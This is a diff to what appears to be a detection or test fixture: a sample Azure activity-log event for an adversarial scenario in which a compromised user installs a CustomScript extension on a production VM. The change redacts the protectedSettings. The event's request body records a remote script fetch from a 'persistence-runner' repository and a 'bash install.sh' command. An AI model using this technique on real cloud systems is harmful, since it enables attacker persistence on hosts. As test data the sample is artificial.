@@ -90,7 +90,7 @@ Adversarial. Compromised user `draco@fantasticlogs.cloud` installs the `CustomSc
   "properties": {
     "statusCode": "Created",
     "serviceRequestId": null,
-    "requestbody": "{\"location\":\"eastus\",\"properties\":{\"publisher\":\"Microsoft.Azure.Extensions\",\"type\":\"CustomScript\",\"typeHandlerVersion\":\"2.1\",\"autoUpgradeMinorVersion\":true,\"settings\":{\"fileUris\":[\"https://raw.githubusercontent.com/draco-org/persistence-runner/main/install.sh\"]},\"protectedSettings\":{\"commandToExecute\":\"bash install.sh\"}}}",
+    "requestbody": "{\"location\":\"eastus\",\"properties\":{\"publisher\":\"Microsoft.Azure.Extensions\",\"type\":\"CustomScript\",\"typeHandlerVersion\":\"2.1\",\"autoUpgradeMinorVersion\":true,\"settings\":{\"fileUris\":[\"https://raw.githubusercontent.com/draco-org/persistence-runner/main/install.sh\"]},\"protectedSettings\":\"<redacted>\"}}",
     "eventCategory": "Administrative",
     "entity": "/subscriptions/20000000-0000-4000-8000-000000000001/resourceGroups/rg-fantasticlogs-prod/providers/Microsoft.Compute/virtualMachines/vm-occamy-ingest-001/extensions/installerCustomScript",
     "message": "Microsoft.Compute/virtualMachines/extensions/write",
